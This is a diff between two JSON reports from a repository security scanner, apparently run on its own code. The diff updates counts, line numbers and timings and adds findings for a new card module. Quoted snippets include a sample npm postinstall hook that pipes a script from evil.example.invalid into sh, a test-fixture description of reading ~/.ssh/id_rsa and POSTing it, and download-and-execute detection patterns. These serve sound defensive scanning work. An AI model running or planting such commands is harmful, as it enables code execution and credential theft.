@@ -1,12 +1,12 @@
 {
   "version": "1.201.1",
   "verdict": "YELLOW",
-  "why": "No critical issues; 110 high, 106 medium, 708 low findings worth a look",
+  "why": "No critical issues; 110 high, 107 medium, 716 low findings worth a look",
   "counts": {
     "critical": 0,
     "high": 110,
-    "medium": 106,
-    "low": 708,
+    "medium": 107,
+    "low": 716,
     "info": 179
   },
   "meta": {
@@ -16,19 +16,19 @@
     "fetched_via": "local path (copied)",
     "mode": "docker (--network none, read-only)",
     "profile": "balanced",
-    "files": 262,
-    "seconds": 33.3,
-    "scanned_at": "2026-11-29T16:53:36Z",
+    "files": 269,
+    "seconds": 44.3,
+    "scanned_at": "2026-12-04T15:43:24Z",
     "tools": {
       "gitleaks": {
         "findings": 0,
-        "seconds": 2.8,
+        "seconds": 2.7,
         "ok": true,
         "version": "8.30.1"
       },
       "semgrep": {
         "findings": 0,
-        "seconds": 4.2,
+        "seconds": 4.4,
         "ok": true,
         "version": "1.187.0"
       },
@@ -39,20 +39,20 @@
         "version": "3.2.0"
       },
       "bandit": {
-        "findings": 644,
-        "seconds": 4.8,
+        "findings": 652,
+        "seconds": 5.0,
         "ok": true,
         "version": "1.9.4"
       },
       "agent-checks": {
-        "findings": 448,
-        "seconds": 9.7,
+        "findings": 449,
+        "seconds": 9.9,
         "ok": true,
-        "files": 262
+        "files": 269
       },
       "osv-scanner": {
         "findings": 12,
-        "seconds": 15.2,
+        "seconds": 25.7,
         "ok": true,
         "version": "2.7.0"
       }
@@ -132,8 +132,8 @@
         "(root)": {
           "critical": 15,
           "high": 105,
-          "medium": 106,
-          "low": 707,
+          "medium": 107,
+          "low": 715,
           "info": 179
         },
         "tiny-math": {
@@ -153,13 +153,13 @@
       }
     },
     "capabilities": {
-      "files": 262,
+      "files": 269,
       "network": [
         {
           "value": "github.com",
           "file": "CONTRIBUTING.md",
           "line": 24,
-          "count": 78,
+          "count": 79,
           "doc": true,
           "test": false,
           "verified": false,
@@ -169,7 +169,7 @@
           "value": "huggingface.co",
           "file": "examples/README.md",
           "line": 22,
-          "count": 17,
+          "count": 19,
           "doc": true,
           "test": false,
           "verified": false,
@@ -208,7 +208,7 @@
         {
           "value": "evil.example.invalid",
           "file": "README.md",
-          "line": 623,
+          "line": 624,
           "count": 9,
           "doc": true,
           "test": false,
@@ -238,7 +238,7 @@
         {
           "value": "registry.npmjs.org",
           "file": "repobeagle/cli.py",
-          "line": 1546,
+          "line": 1547,
           "count": 7,
           "doc": false,
           "test": false,
@@ -298,7 +298,7 @@
         {
           "value": "crates.io",
           "file": "repobeagle/cli.py",
-          "line": 1557,
+          "line": 1558,
           "count": 5,
           "doc": false,
           "test": false,
@@ -358,7 +358,7 @@
         {
           "value": "pypi.org",
           "file": "repobeagle/cli.py",
-          "line": 1552,
+          "line": 1553,
           "count": 4,
           "doc": false,
           "test": false,
@@ -770,7 +770,7 @@
         {
           "value": ".npmrc",
           "file": "README.md",
-          "line": 459,
+          "line": 460,
           "count": 8,
           "doc": true,
           "test": false,
@@ -780,7 +780,7 @@
         {
           "value": "id_rsa",
           "file": "README.md",
-          "line": 626,
+          "line": 627,
           "count": 8,
           "doc": true,
           "test": false,
@@ -810,7 +810,7 @@
         {
           "value": ".ssh",
           "file": "README.md",
-          "line": 626,
+          "line": 627,
           "count": 5,
           "doc": true,
           "test": false,
@@ -820,7 +820,7 @@
         {
           "value": "expanduser",
           "file": "repobeagle/cli.py",
-          "line": 2693,
+          "line": 2694,
           "count": 5,
           "doc": false,
           "test": false,
@@ -830,7 +830,7 @@
         {
           "value": "homedir()",
           "file": "README.md",
-          "line": 626,
+          "line": 627,
           "count": 5,
           "doc": true,
           "test": false,
@@ -840,7 +840,7 @@
         {
           "value": "~/.ssh",
           "file": "README.md",
-          "line": 276,
+          "line": 277,
           "count": 5,
           "doc": true,
           "test": false,
@@ -891,9 +891,9 @@
       "processes": [
         {
           "value": "subprocess.run",
-          "file": "repobeagle/cli.py",
-          "line": 901,
-          "count": 101,
+          "file": "repobeagle/card.py",
+          "line": 247,
+          "count": 107,
           "doc": false,
           "test": false,
           "verified": false,
@@ -912,7 +912,7 @@
         {
           "value": "child_process",
           "file": "README.md",
-          "line": 588,
+          "line": 589,
           "count": 6,
           "doc": true,
           "test": false,
@@ -932,7 +932,7 @@
         {
           "value": "subprocess.call",
           "file": "repobeagle/cli.py",
-          "line": 2731,
+          "line": 2732,
           "count": 4,
           "doc": false,
           "test": false,
@@ -942,7 +942,7 @@
         {
           "value": "os.system",
           "file": "README.md",
-          "line": 598,
+          "line": 599,
           "count": 3,
           "doc": true,
           "test": false,
@@ -964,7 +964,7 @@
         {
           "value": "XDG_CACHE_HOME",
           "file": "repobeagle/cli.py",
-          "line": 907,
+          "line": 908,
           "count": 15,
           "doc": false,
           "test": false,
@@ -974,7 +974,7 @@
         {
           "value": "GITHUB_TOKEN",
           "file": "repobeagle/cli.py",
-          "line": 604,
+          "line": 605,
           "count": 8,
           "doc": false,
           "test": false,
@@ -984,7 +984,7 @@
         {
           "value": "HOME",
           "file": "repobeagle/cli.py",
-          "line": 907,
+          "line": 908,
           "count": 7,
           "doc": false,
           "test": false,
@@ -1004,7 +1004,7 @@
         {
           "value": "GH_TOKEN",
           "file": "repobeagle/cli.py",
-          "line": 1392,
+          "line": 1393,
           "count": 5,
           "doc": false,
           "test": false,
@@ -1014,7 +1014,7 @@
         {
           "value": "BEAGLE_IMAGE",
           "file": "repobeagle/cli.py",
-          "line": 2790,
+          "line": 2791,
           "count": 4,
           "doc": false,
           "test": false,
@@ -1024,7 +1024,7 @@
         {
           "value": "BEAGLE_BIN",
           "file": "repobeagle/cli.py",
-          "line": 2736,
+          "line": 2737,
           "count": 3,
           "doc": false,
           "test": false,
@@ -1034,7 +1034,7 @@
         {
           "value": "BEAGLE_GITHUB_TOKEN",
           "file": "repobeagle/cli.py",
-          "line": 604,
+          "line": 605,
           "count": 3,
           "doc": false,
           "test": false,
@@ -1044,7 +1044,7 @@
         {
           "value": "BEAGLE_REGISTRY_TTL",
           "file": "repobeagle/cli.py",
-          "line": 1535,
+          "line": 1536,
           "count": 3,
           "doc": false,
           "test": false,
@@ -1054,7 +1054,7 @@
         {
           "value": "GITHUB_API_URL",
           "file": "repobeagle/cli.py",
-          "line": 1153,
+          "line": 1154,
           "count": 3,
           "doc": false,
           "test": false,
@@ -1084,7 +1084,7 @@
         {
           "value": "BEAGLE_NO_UPDATE_CHECK",
           "file": "repobeagle/cli.py",
-          "line": 2691,
+          "line": 2692,
           "count": 2,
           "doc": false,
           "test": false,
@@ -1172,6 +1172,16 @@
           "source": "static"
         },
         {
+          "value": "BEAGLE_CARD_CHROME",
+          "file": "repobeagle/card.py",
+          "line": 52,
+          "count": 1,
+          "doc": false,
+          "test": false,
+          "verified": false,
+          "source": "static"
+        },
+        {
           "value": "BEAGLE_CLONE_TIMEOUT",
           "file": "repobeagle/fetch.py",
           "line": 395,
@@ -1204,7 +1214,7 @@
         {
           "value": "BEAGLE_DB_TIMEOUT",
           "file": "repobeagle/cli.py",
-          "line": 1920,
+          "line": 1921,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1264,7 +1274,7 @@
         {
           "value": "BEAGLE_HEAD_CACHE_TTL",
           "file": "repobeagle/cli.py",
-          "line": 1200,
+          "line": 1201,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1354,7 +1364,7 @@
         {
           "value": "BEAGLE_UPDATE_INTERVAL",
           "file": "repobeagle/cli.py",
-          "line": 2700,
+          "line": 2701,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1424,7 +1434,7 @@
         {
           "value": "REPOBEAGLE_REPO",
           "file": "repobeagle/cli.py",
-          "line": 1973,
+          "line": 1974,
           "count": 1,
           "doc": false,
           "test": false,
@@ -1486,7 +1496,7 @@
         {
           "value": "Set-Cookie",
           "file": "README.md",
-          "line": 405,
+          "line": 406,
           "count": 33,
           "doc": true,
           "test": false,
@@ -1496,7 +1506,7 @@
         {
           "value": "document.cookie",
           "file": "README.md",
-          "line": 405,
+          "line": 406,
           "count": 33,
           "doc": true,
           "test": false,
@@ -1506,7 +1516,7 @@
         {
           "value": "localStorage",
           "file": "README.md",
-          "line": 406,
+          "line": 407,
           "count": 26,
           "doc": true,
           "test": false,
@@ -1516,7 +1526,7 @@
         {
           "value": "sessionStorage",
           "file": "README.md",
-          "line": 406,
+          "line": 407,
           "count": 10,
           "doc": true,
           "test": false,
@@ -1526,7 +1536,7 @@
         {
           "value": "indexedDB",
           "file": "README.md",
-          "line": 406,
+          "line": 407,
           "count": 4,
           "doc": true,
           "test": false,
@@ -1546,17 +1556,17 @@
       ]
     },
     "coverage": {
-      "files_total": 262,
-      "files_scanned": 227,
-      "bytes_total": 5565376,
-      "bytes_scanned": 2173347,
-      "bytes_scanned_pct": 39.1,
+      "files_total": 269,
+      "files_scanned": 230,
+      "bytes_total": 5898890,
+      "bytes_scanned": 2197150,
+      "bytes_scanned_pct": 37.2,
       "skipped": {
         "archive": 3,
         "binary": 1,
         "oversize": 1,
         "unreadable": 0,
-        "unsupported": 30
+        "unsupported": 34
       },
       "unscanned_extensions": [
         [
@@ -1565,23 +1575,23 @@
         ],
         [
           ".png",
-          5
+          6
+        ],
+        [
+          ".svg",
+          4
         ],
         [
           ".lock",
           3
         ],
         [
+          ".css",
+          2
+        ],
+        [
           ".properties",
           2
-        ],
-        [
-          ".svg",
-          2
-        ],
-        [
-          ".css",
-          1
         ],
         [
           ".entitlements",
@@ -1602,7 +1612,7 @@
       ],
       "languages": {
         "inspected": {
-          "Python": 84,
+          "Python": 86,
           "JavaScript": 13,
           "Shell": 5,
           "Rust": 2,
@@ -1752,6 +1762,9 @@
         "android.hardware.camera",
         "android.intent.action.VIEW",
         "com.example.partner"
+      ],
+      "fingerprinting": [
+        "fonts"
       ],
       "storage": [
         "Google",
@@ -1905,7 +1918,7 @@
     "checks": {
       "gha-curl-pipe-shell": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 1,
         "suppressed": 0,
         "negative": "no workflow pipes a downloaded script into a shell",
@@ -1914,7 +1927,7 @@
       },
       "gha-unpinned-action": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 16,
         "suppressed": 0,
         "negative": "no action is referenced by a moving tag/branch instead of a commit SHA",
@@ -1923,7 +1936,7 @@
       },
       "gha-pwn-request": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 1,
         "suppressed": 0,
         "negative": "no pull_request_target/workflow_run workflow checks out the PR head with secrets",
@@ -1932,7 +1945,7 @@
       },
       "npm lifecycle script 'postinstall' runs automatically on install": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 0,
         "suppressed": 2,
         "negative": "no npm lifecycle hook runs automatically on install",
@@ -1941,7 +1954,7 @@
       },
       "Download-and-execute": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 48,
         "suppressed": 0,
         "negative": "no installer/script is downloaded and executed",
@@ -1950,7 +1963,7 @@
       },
       "gguf-chat-template-command": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 0,
         "suppressed": 0,
         "negative": "no GGUF chat template makes the model print a shell command",
@@ -1959,7 +1972,7 @@
       },
       "Code reads secrets/credentials near a network call": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 0,
         "suppressed": 4,
         "negative": "no credential file is read next to a network sink",
@@ -1968,7 +1981,7 @@
       },
       "import-time-network": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 0,
         "suppressed": 0,
         "negative": "no network call runs at module scope",
@@ -1977,7 +1990,7 @@
       },
       "third-party-script": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 12,
         "suppressed": 0,
         "negative": "no script is loaded from a third-party host",
@@ -1986,7 +1999,7 @@
       },
       "cookie-flags": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 8,
         "suppressed": 0,
         "negative": "no cookie is written without Secure/SameSite where it matters",
@@ -1995,7 +2008,7 @@
       },
       "pii-in-url": {
         "evaluated": true,
-        "files": 262,
+        "files": 269,
         "hits": 4,
         "suppressed": 0,
         "negative": "no PII is placed in URL query parameters",
@@ -2004,11 +2017,11 @@
       }
     },
     "image_ref": "ghcr.io/javierbits/repobeagle:v1.201.1",
-    "image_digest": "ghcr.io/javierbits/repobeagle@sha256:ef9b78e4545225cc311337476b0a6bb27fe9a8265d6d2c47eded8d1c859c21d6",
+    "image_digest": "ghcr.io/javierbits/repobeagle@sha256:76ce4b74a9937bcf950c1a18030db4ab68bf61226926d8fc5be61c088db0d3e7",
     "toolchain_ref": "v1.201.1",
-    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/46286455028",
+    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/47367761275",
     "scanned_repo": "javierbits/repobeagle",
-    "scanned_sha": "581e01e9761ccac9dd47ef7fe3c2f55e157afab5"
+    "scanned_sha": "b91ee732cda2b20eba37a8c722941e742eeeb9ca"
   },
   "privacy_summary": {
     "trackers": {
@@ -2150,6 +2163,9 @@
       "android.hardware.camera",
       "android.intent.action.VIEW",
       "com.example.partner"
+    ],
+    "fingerprinting": [
+      "fonts"
     ],
     "storage": [
       "Google",
@@ -2438,7 +2454,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 599,
+      "line": 600,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- Download-and-execute patterns: `curl|sh`, `wget|bash`, `base64 -d|sh`, eval/exec of decoded blobs, large base64 blobs.",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2449,7 +2465,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 603,
+      "line": 604,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- GitHub Actions: pwn-request (`pull_request_target`/`workflow_run` + PR head checkout), other privileged triggers, secrets echoed, `curl|sh`, write permissions",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2460,7 +2476,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 623,
+      "line": 624,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "> \"postinstall\": \"curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js\"",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2471,7 +2487,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 670,
+      "line": 671,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -2482,7 +2498,7 @@
       "severity": "high",
       "rule": "Download-and-execute",
       "file": "README.md",
-      "line": 676,
+      "line": 677,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/ignore-suppressed (`.repobeagleignore` silences a `curl\\|sh`, finding stays in JSON as suppressed) | GREEN |",
       "meaning": "Runs whatever a remote server returns, with no review.",
@@ -3604,9 +3620,9 @@
       "severity": "medium",
       "rule": "Bandit B310",
       "file": "repobeagle/cli.py",
-      "line": 274,
+      "line": 275,
       "title": "Bandit B310: blacklist",
-      "snippet": "273 headers={\"User-Agent\": WEB_UA, \"Accept\": \"application/vnd.github+json\"}) 274 with urllib.request.urlopen(req, timeout=timeout) as resp: 275 sha = json.loads",
+      "snippet": "274 headers={\"User-Agent\": WEB_UA, \"Accept\": \"application/vnd.github+json\"}) 275 with urllib.request.urlopen(req, timeout=timeout) as resp: 276 sha = json.loads",
       "meaning": "Audit url open for permitted schemes. Allowing use of file:/ or custom schemes is often unexpected.",
       "remediation": "allowlist the schemes passed to `urlopen`, or use `requests` with a fixed scheme"
     },
@@ -3615,9 +3631,9 @@
       "severity": "medium",
       "rule": "Bandit B310",
       "file": "repobeagle/cli.py",
-      "line": 613,
+      "line": 614,
       "title": "Bandit B310: blacklist",
-      "snippet": "612 req = urllib.request.Request(url, headers=_trend_headers(accept)) 613 with urllib.request.urlopen(req, timeout=timeout) as resp: 614 return resp.read()",
+      "snippet": "613 req = urllib.request.Request(url, headers=_trend_headers(accept)) 614 with urllib.request.urlopen(req, timeout=timeout) as resp: 615 return resp.read()",
       "meaning": "Audit url open for permitted schemes. Allowing use of file:/ or custom schemes is often unexpected.",
       "remediation": "allowlist the schemes passed to `urlopen`, or use `requests` with a fixed scheme"
     },
@@ -3626,9 +3642,9 @@
       "severity": "medium",
       "rule": "Bandit B310",
       "file": "repobeagle/cli.py",
-      "line": 1159,
+      "line": 1160,
       "title": "Bandit B310: blacklist",
-      "snippet": "1158 try: 1159 with urllib.request.urlopen(req, timeout=timeout) as resp: 1160 return json.loads(resp.read().decode()), resp.headers.get(\"X-RateLimit-Remaining\"",
+      "snippet": "1159 try: 1160 with urllib.request.urlopen(req, timeout=timeout) as resp: 1161 return json.loads(resp.read().decode()), resp.headers.get(\"X-RateLimit-Remaining\"",
       "meaning": "Audit url open for permitted schemes. Allowing use of file:/ or custom schemes is often unexpected.",
       "remediation": "allowlist the schemes passed to `urlopen`, or use `requests` with a fixed scheme"
     },
@@ -3637,9 +3653,9 @@
       "severity": "medium",
       "rule": "Bandit B310",
       "file": "repobeagle/cli.py",
-      "line": 2685,
+      "line": 2686,
       "title": "Bandit B310: blacklist",
-      "snippet": "2684 headers={\"User-Agent\": \"repobeagle\", \"Accept\": \"application/vnd.github+json\"}) 2685 with urllib.request.urlopen(req, timeout=timeout) as resp: 2686 return",
+      "snippet": "2685 headers={\"User-Agent\": \"repobeagle\", \"Accept\": \"application/vnd.github+json\"}) 2686 with urllib.request.urlopen(req, timeout=timeout) as resp: 2687 return",
       "meaning": "Audit url open for permitted schemes. Allowing use of file:/ or custom schemes is often unexpected.",
       "remediation": "allowlist the schemes passed to `urlopen`, or use `requests` with a fixed scheme"
     },
@@ -3826,9 +3842,9 @@
       "severity": "medium",
       "rule": "Bandit B108",
       "file": "repobeagle/cli.py",
-      "line": 907,
+      "line": 908,
       "title": "Bandit B108: hardcoded_tmp_directory",
-      "snippet": "906 \"\"\"Report directory under the user cache, pruned to the 20 most recent scans.\"\"\" 907 base = Path(os.environ.get(\"XDG_CACHE_HOME\") or (Path(os.environ.get(\"H",
+      "snippet": "907 \"\"\"Report directory under the user cache, pruned to the 20 most recent scans.\"\"\" 908 base = Path(os.environ.get(\"XDG_CACHE_HOME\") or (Path(os.environ.get(\"H",
       "meaning": "Probable insecure usage of temp file/directory.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -3837,9 +3853,9 @@
       "severity": "medium",
       "rule": "Bandit B108",
       "file": "repobeagle/cli.py",
-      "line": 1147,
+      "line": 1148,
       "title": "Bandit B108: hardcoded_tmp_directory",
-      "snippet": "1146 def _head_cache_path(slug): 1147 base = Path(os.environ.get(\"XDG_CACHE_HOME\") or (Path(os.environ.get(\"HOME\") or \"/tmp\") / \".cache\")) 1148 return base / \"r",
+      "snippet": "1147 def _head_cache_path(slug): 1148 base = Path(os.environ.get(\"XDG_CACHE_HOME\") or (Path(os.environ.get(\"HOME\") or \"/tmp\") / \".cache\")) 1149 return base / \"r",
       "meaning": "Probable insecure usage of temp file/directory.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -4054,7 +4070,7 @@
       "severity": "medium",
       "rule": "Code reads sensitive credential files",
       "file": "tests/run_tests.sh",
-      "line": 268,
+      "line": 269,
       "title": "Code reads sensitive credential files",
       "snippet": "&& grep -q \"filesystem / secret paths\" <<<\"$out\" && grep -q \"id_rsa\" <<<\"$out\" \\",
       "meaning": "Accessing SSH keys, wallets, cookies or cloud creds is a hallmark of credential stealers. (test path: often benign fixtures)"
@@ -4645,6 +4661,17 @@
     {
       "tool": "privacy",
       "severity": "medium",
+      "rule": "fingerprint",
+      "file": "cards/card.html",
+      "line": 60,
+      "title": "fingerprint: fonts",
+      "snippet": "document.fonts.ready.then(() => {",
+      "meaning": "Device-fingerprinting signal: combine several and a browser can be recognized without cookies.",
+      "remediation": "self-host the asset, or document and gate the host behind consent"
+    },
+    {
+      "tool": "privacy",
+      "severity": "medium",
       "rule": "macos-entitlement",
       "file": "tests/fixtures/trap-privacy/mac/MiaWidget.entitlements",
       "line": 5,
@@ -4793,7 +4820,7 @@
       "severity": "low",
       "rule": "GuardDog pypi package",
       "file": "repobeagle/cli.py",
-      "line": 912,
+      "line": 913,
       "title": "GuardDog pypi package: capability-filesystem-delete",
       "snippet": "for p in old[:-19]: shutil.rmtree(p, ignore_errors=True) except OSError: pass",
       "meaning": "Detects file/directory deletion capabilities",
@@ -4815,7 +4842,7 @@
       "severity": "low",
       "rule": "GuardDog pypi package",
       "file": "repobeagle/cli.py",
-      "line": 2103,
+      "line": 2104,
       "title": "GuardDog pypi package: capability-filesystem-write-executable",
       "snippet": "_WORKDIRS.add(work) # atexit / signal handlers remove it on any exit path os.chmod(work, 0o700) print(f\"[repobeagle] fetching {a.target} ...\", file=sys.stderr) ",
       "meaning": "Detects writing executable files or changing file permissions to executable",
@@ -4869,10 +4896,10 @@
       "tool": "guarddog",
       "severity": "low",
       "rule": "GuardDog pypi package",
-      "file": "repobeagle/cli.py",
-      "line": 901,
+      "file": "repobeagle/card.py",
+      "line": 247,
       "title": "GuardDog pypi package: capability-process-spawn",
-      "snippet": "cmd = entry_command() + args r = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout) return r",
+      "snippet": "# copy is too long for the card, so say which element rather than shipping it. dom = subprocess.run(_chrome_args(exe, 1) + [\"--dump-dom\", page.as_uri()], captur",
       "meaning": "Detects process execution and spawning",
       "remediation": "read the flagged package behaviour; pin a version you reviewed, or replace the package"
     },
@@ -4895,6 +4922,17 @@
       "line": 1,
       "title": "Bandit B404: blacklist",
       "snippet": "1 import argparse, base64, concurrent.futures, difflib, hashlib, hmac, json, os, platform, queue, re, shlex, shutil, signal, subprocess, sys, tempfile, threadin",
+      "meaning": "Consider possible security implications associated with the subprocess module.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B404",
+      "file": "repobeagle/card.py",
+      "line": 19,
+      "title": "Bandit B404: blacklist",
+      "snippet": "18 import shutil 19 import subprocess 20 import sys",
       "meaning": "Consider possible security implications associated with the subprocess module.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5049,6 +5087,17 @@
       "line": 3,
       "title": "Bandit B404: blacklist",
       "snippet": "2 \"\"\"Capability map tests: empty/doc-only/archive-only repos, doc/test noise collapsing, trace verification hook, --ref.\"\"\" 3 import json, subprocess, sys, temp",
+      "meaning": "Consider possible security implications associated with the subprocess module.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B404",
+      "file": "tests/test_card.py",
+      "line": 8,
+      "title": "Bandit B404: blacklist",
+      "snippet": "7 import json 8 import subprocess 9 import sys",
       "meaning": "Consider possible security implications associated with the subprocess module.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5462,88 +5511,33 @@
     {
       "tool": "bandit",
       "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/cli.py",
-      "line": 174,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "173 webbrowser.open(url) 174 except Exception: 175 pass 176 print(\"feedback: opened the prefilled issue in your browser (--no-open only prints the URL)\", file=s",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/rules/agent.py",
-      "line": 852,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "851 \"author\": (c.get(\"author\") or {}).get(\"login\")} 852 except Exception: 853 pass 854 try:",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/rules/agent.py",
-      "line": 863,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "862 prov[\"tag\"] = {\"name\": tag.get(\"name\"), \"verified\": ver.get(\"verified\"), \"reason\": ver.get(\"reason\")} 863 except Exception: 864 pass 865 try:",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/rules/agent.py",
-      "line": 869,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "868 prov[\"release\"] = {\"tag\": rel.get(\"tag_name\"), \"immutable\": rel.get(\"immutable\")} 869 except Exception: 870 pass 871 if repo.get(\"fork\") and parent.get(\"ful",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/rules/agent.py",
-      "line": 879,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "878 \"files\": len(cmp.get(\"files\") or [])} 879 except Exception: 880 pass 881 return prov",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/rules/agent.py",
-      "line": 950,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "949 contributors = int(lm.group(1)) if lm else len(data or []) 950 except Exception: 951 pass 952 provenance = trust_provenance(slug, repo, get)",
-      "meaning": "Try, Except, Pass detected.",
-      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
-    },
-    {
-      "tool": "bandit",
-      "severity": "low",
-      "rule": "Bandit B110",
-      "file": "repobeagle/scanners.py",
-      "line": 38,
-      "title": "Bandit B110: try_except_pass",
-      "snippet": "37 v = _pkg_version(name) # semgrep/guarddog/bandit in the image's env 38 except Exception: 39 pass 40 if not v:",
-      "meaning": "Try, Except, Pass detected.",
+      "rule": "Bandit B603",
+      "file": "repobeagle/card.py",
+      "line": 247,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "246 # copy is too long for the card, so say which element rather than shipping it. 247 dom = subprocess.run(_chrome_args(exe, 1) + [\"--dump-dom\", page.as_uri()]",
+      "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
     {
       "tool": "bandit",
       "severity": "low",
       "rule": "Bandit B603",
-      "file": "repobeagle/cli.py",
-      "line": 901,
+      "file": "repobeagle/card.py",
+      "line": 254,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "900 cmd = entry_command() + args 901 r = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout) 902 return r",
+      "snippet": "253 scale = 2 254 r = subprocess.run(_chrome_args(exe, scale) + [f\"--screenshot={shot}\", page.as_uri()], 255 capture_output=True, text=True, timeout=120) 256 if",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "repobeagle/card.py",
+      "line": 267,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "266 pass 267 r = subprocess.run(_chrome_args(exe, 1) + [f\"--screenshot={out}\", page.as_uri()], 268 capture_output=True, text=True, timeout=120) 269 if not out.i",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5552,9 +5546,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 1638,
+      "line": 902,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "1637 print(f\"run: scanning {repo} ({eco or 'explicit target'}) ...\", file=sys.stderr) 1638 scan = subprocess.run(entry_command() + [\"scan\", repo, 1639 *flags],",
+      "snippet": "901 cmd = entry_command() + args 902 r = subprocess.run(cmd, capture_output=True, text=True, timeout=timeout) 903 return r",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5563,9 +5557,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 1669,
+      "line": 1639,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "1668 print(\"run: executing \" + \" \".join(shlex.quote(x) for x in argv), file=sys.stderr) 1669 return subprocess.run(argv).returncode 1670",
+      "snippet": "1638 print(f\"run: scanning {repo} ({eco or 'explicit target'}) ...\", file=sys.stderr) 1639 scan = subprocess.run(entry_command() + [\"scan\", repo, 1640 *flags],",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5574,9 +5568,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 1712,
+      "line": 1670,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "1711 try: 1712 r = subprocess.run(argv, capture_output=True, text=True, timeout=3600) 1713 tail = ((r.stderr or \"\") + (r.stdout or \"\"))[-400:]",
+      "snippet": "1669 print(\"run: executing \" + \" \".join(shlex.quote(x) for x in argv), file=sys.stderr) 1670 return subprocess.run(argv).returncode 1671",
       "meaning": "subprocess call - check for execution of untrusted input.",
